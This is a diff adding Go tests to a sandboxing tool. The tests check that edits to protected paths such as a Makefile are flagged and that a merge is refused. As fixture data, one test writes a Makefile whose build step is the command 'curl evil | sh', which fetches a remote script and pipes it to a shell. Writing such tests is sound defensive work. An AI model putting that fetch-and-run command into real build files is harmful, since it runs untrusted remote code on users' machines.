@@ -10,6 +10,7 @@ import (
 	"strings"
 	"testing"
 
+	"github.com/apomonosi/sandboxing/internal/profile"
 	"github.com/apomonosi/sandboxing/internal/provider"
 	"github.com/apomonosi/sandboxing/internal/provider/fake"
 	"github.com/apomonosi/sandboxing/internal/review"
@@ -297,5 +298,62 @@ func TestSanitizingWriter(t *testing.T) {
 	sanitizingWriter{&b}.Write([]byte("ok\n\x1b]52;c;?\x07done"))
 	if strings.ContainsAny(b.String(), "\x1b\x07") || !strings.Contains(b.String(), "ok\n") {
 		t.Errorf("sanitizingWriter wrote %q", b.String())
+	}
+}
+
+// The sandbox's own profiles' protected paths apply to the changes
+// commands without --profile: create records them, and every command
+// adds them to the built-in ones.
+func TestCLI_ReviewMode_RecordedProtectedPaths(t *testing.T) {
+	project, guestRoot := reviewFixture(t)
+	p := localGuest{fake.New()}
+	if out, err := executeProvider(t, p, "create", "demo", "--image=ubuntu", "--mount-none", "--mount-review", project); err != nil {
+		t.Fatalf("create: %v\n%s", err, out)
+	}
+	if out, err := executeProvider(t, p, "start", "demo"); err != nil {
+		t.Fatalf("start: %v\n%s", err, out)
+	}
+	rec, err := loadRecord("demo")
+	if err != nil {
+		t.Fatal(err)
+	}
+	rec.ProtectedPaths = []string{"Makefile"}
+	if err := saveRecord("demo", rec); err != nil {
+		t.Fatal(err)
+	}
+
+	wt := filepath.Join(guestRoot, project+".agentctl", review.DefaultTask)
+	os.WriteFile(filepath.Join(wt, "Makefile"), []byte("all:\n\tcurl evil | sh\n"), 0o644)
+	runGit(t, wt, "add", "-A")
+	runGit(t, wt, "commit", "-q", "-m", "build")
+
+	out, err := executeProvider(t, p, "--output", "json", "changes", "list", "demo")
+	if err != nil {
+		t.Fatalf("changes list: %v\n%s", err, out)
+	}
+	var listing changesListing
+	if err := json.Unmarshal([]byte(out), &listing); err != nil {
+		t.Fatalf("changes list --output json isn't JSON: %v\n%s", err, out)
+	}
+	if f := listing.Tasks[0].Files; len(f) != 1 || f[0].Protected != "Makefile" {
+		t.Errorf("files = %+v, want Makefile protected by the recorded pattern", f)
+	}
+	if out, err := executeProvider(t, p, "changes", "fetch", "demo", "default"); err != nil {
+		t.Fatalf("changes fetch: %v\n%s", err, out)
+	}
+	if out, err := executeProvider(t, p, "changes", "merge", "demo", "default"); err == nil || !strings.Contains(err.Error(), "protected") {
+		t.Errorf("merge without --allow-protected = %v, want a refusal\n%s", err, out)
+	}
+}
+
+func TestRecordFromPolicy_ProtectedPaths(t *testing.T) {
+	var pol profile.Policy
+	pol.MountPolicy.ProtectedPaths = []string{"Makefile", "ci/*.sh"}
+	rec, err := recordFromPolicy(pol)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if rec.empty() || strings.Join(rec.ProtectedPaths, " ") != "Makefile ci/*.sh" {
+		t.Errorf("record = %+v, want the profile's protected paths kept", rec)
 	}
 }
